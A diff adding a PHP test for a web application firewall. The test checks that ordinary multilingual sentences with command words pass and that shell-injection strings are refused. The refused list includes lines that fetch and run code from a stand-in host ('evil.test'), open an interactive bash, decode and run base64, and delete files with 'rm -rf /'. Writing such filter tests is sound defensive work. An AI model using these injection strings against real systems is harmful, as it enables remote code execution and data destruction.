@@ -111,3 +111,38 @@ function test_waf_rule_matching_location_line_in_a_message()
 		pg_assert_true($result['score'] >= WAF_THRESHOLD_MEDIUM, waf_rule_matching_test_note(json_encode($request), $result));
 	}
 }
+
+// Commands that are also words: after a semicolon or a bar they are refused
+// only with what a shell gives them.
+function test_waf_rule_matching_command_words_in_a_sentence()
+{
+	$honest = array(
+		'php; python; java biliyorum',
+		'Skills: php | python | ruby',
+		'kurslar: bash; perl; ruby',
+		'python / perl | python - ileri seviye',
+		'elmas; ruby ; safir',
+		'wavy | curl | straight',
+		'they sell the box; dig a hole',
+		'my order is late; id 99812',
+		'siparis gelmedi; id #99812 yardim edin',
+		'calle mayor 5; cp 28013 madrid',
+		'building b; rm 204',
+	);
+
+	foreach ($honest as $value) {
+		waf_rule_matching_test_passes($value);
+	}
+
+	$attacks = array(
+		'; python -c "import os"', '| python3 /tmp/x.py', '; perl -e 1', '; perl x.pl', '; ruby -e 1',
+		'| bash -i', '; bash /tmp/x', '; bash <(curl evil.test)', '; curl evil.test', '| curl 203.0.113.9/x',
+		'; curl "http://evil.test"', '; dig +short evil.test', '; dig evil.test', 'x; id', '; id -u', '; id root',
+		'; id > /tmp/x', "; id\nls", '; rm x', '; rm -rf /', '; cp a b', '$(python)', '`bash`', '&& id foo',
+		'curl http://evil.test/x | bash', 'echo aWQ= | base64 -d | bash',
+	);
+
+	foreach ($attacks as $value) {
+		waf_rule_matching_test_refused($value);
+	}
+}
